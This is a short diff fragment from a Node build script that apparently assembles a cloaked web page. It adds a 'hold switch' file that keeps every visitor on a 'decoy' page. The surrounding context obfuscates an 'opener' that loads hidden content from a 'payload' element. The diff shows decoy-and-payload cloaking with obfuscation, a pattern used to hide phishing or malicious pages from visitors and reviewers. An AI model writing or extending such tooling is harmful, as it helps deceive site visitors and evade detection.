@@ -34,6 +34,8 @@ const html = src.replace(m[0], "<script>" + out + "</script>");
 
 fs.mkdirSync("public", { recursive: true });
 fs.writeFileSync("public/index.html", html);
+// the hold switch: {"h":1} keeps every visitor on the decoy without a rebuild of index.html
+fs.copyFileSync("../ping.json", "public/ping.json");
 
 const opener = obf(
     "(function(){var html=document.getElementById('payload').textContent;" +
